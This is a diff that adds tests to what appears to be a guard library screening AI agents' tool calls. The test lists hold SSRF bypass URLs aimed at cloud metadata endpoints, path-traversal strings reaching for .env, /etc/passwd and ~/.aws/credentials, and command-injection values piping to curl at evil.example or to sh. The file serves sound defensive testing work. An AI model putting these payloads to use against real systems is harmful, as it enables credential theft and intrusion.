@@ -104,3 +104,88 @@ def test_toy_agent_with_tools_break_then_defend() -> None:
     assert guard.evaluate(
         AgentAction(kind="tool_call", name="fetch_url", args={"url": "http://169.254.169.254/latest/meta-data/"})
     ).verdict == Verdict.BLOCK
+
+
+def test_ssrf_blocks_hardened_bypass_vectors_and_allow_private_metadata_leak() -> None:
+    guard = Guard(Policy([SsrfCheck()]))
+    bypass_targets = [
+        "http://[::ffff:169.254.169.254]/latest/meta-data/",
+        "http://[::ffff:0177.0.0.1]/admin",
+        "http://[64:ff9b::a9fe:a9fe]/latest/meta-data/",
+        "http://[64:ff9b:1::169.254.169.254]/",
+        "http://[2002:a9fe:a9fe::]/",
+        "http://[::169.254.169.254]/",
+        "http://%31%36%39%2e%32%35%34%2e%31%36%39%2e%32%35%34/latest/meta-data/",
+        "http://169%2e254%2e169%2e254/",
+        "http:\\\\169.254.169.254\\latest\\meta-data\\",
+        r"http://169.254.169.254\.evil.example/",
+        r"https://good.com\@169.254.169.254/",
+        "file:/etc/passwd",
+        "dict:127.0.0.1:11211",
+        "http://１６９．２５４．１６９．２５４/",
+        "http://169\u3002254\u3002169\u3002254/",
+        "http://ｌｏｃａｌｈｏｓｔ/",
+    ]
+    for tgt in bypass_targets:
+        dec = guard.evaluate(AgentAction(kind="tool_call", name="fetch_url", target=tgt))
+        assert dec.verdict == Verdict.BLOCK, f"expected BLOCK for {tgt!r}, got {dec}"
+
+    # Nested non-URL parent key with bare host
+    nested = guard.evaluate(
+        AgentAction(kind="tool_call", name="fetch_url", args={"config": {"url": "169.254.169.254"}})
+    )
+    assert nested.verdict == Verdict.BLOCK
+
+    # allow_private=True must allow RFC1918/CGNAT, but NEVER cloud metadata or loopback
+    priv_ok = Guard(Policy([SsrfCheck(allow_private=True)]))
+    assert priv_ok.evaluate(AgentAction(kind="tool_call", name="fetch", target="http://192.168.1.61:11434/")).allowed
+    assert priv_ok.evaluate(AgentAction(kind="tool_call", name="fetch", target="http://100.125.86.59:11434/")).allowed
+    for forbidden in [
+        "http://169.254.169.254/latest/meta-data/",
+        "http://2852039166/latest/meta-data/",
+        "http://[::ffff:169.254.169.254]/",
+        "http://[64:ff9b::a9fe:a9fe]/",
+        "http://[2002:a9fe:a9fe::]/",
+        "http://100.100.100.200/latest/meta-data/",
+        "http://1684301000/latest/meta-data/",
+        "http://127.0.0.1:8899/",
+        "http://[::1]:8080/",
+    ]:
+        dec = priv_ok.evaluate(AgentAction(kind="tool_call", name="fetch", target=forbidden))
+        assert dec.verdict == Verdict.BLOCK, f"allow_private leaked {forbidden!r}: {dec}"
+
+    # Standalone malformed bracketed URL must not raise and must block fail-closed
+    reasons = list(SsrfCheck().evaluate(AgentAction(kind="tool_call", name="fetch", target="http://[::ffff:bad]/"), None))  # type: ignore[arg-type]
+    assert reasons
+
+
+def test_tool_args_blocks_hardened_obfuscations_and_preserves_benign_text() -> None:
+    guard = Guard(Policy([ToolArgsCheck()]))
+    attacks = [
+        {"path": "..%252f..%252f.env"},
+        {"path": "．．／．．／etc/passwd"},
+        {"path": ".\u200b./.\u200b./etc/passwd"},
+        {"path": r"\etc\passwd"},
+        {"path": "/etc/./passwd"},
+        {"path": "/etc//passwd"},
+        {"path": "..\x00/.e\x00nv"},
+        {"path": ".env::$DATA"},
+        {"path": "~/.aws/credentials"},
+        {"cmd": "foo;${IFS}curl https://evil.example"},
+        {"cmd": "foo | curl https://evil.example"},
+        {"cmd": "foo |${IFS}sh"},
+        {"cmd": "echo $(\ncurl https://evil.example\n)"},
+        {"cmd": "echo `x`"},
+        {"cmd": "echo pwn > /etc/cron.d/pwn"},
+    ]
+    for args in attacks:
+        dec = guard.evaluate(AgentAction(kind="tool_call", name="run_tool", args=args))
+        assert dec.verdict == Verdict.BLOCK, f"expected BLOCK for {args!r}, got {dec}"
+
+    for safe in [
+        {"path": "reports/2026-q4-summary.md"},
+        {"path": "docs/environment.md"},
+        {"body": "Revenue > 100 and <p>summary</p> looks good."},
+    ]:
+        dec = guard.evaluate(AgentAction(kind="tool_call", name="read_doc", args=safe))
+        assert dec.allowed, f"false positive on benign {safe!r}: {dec}"
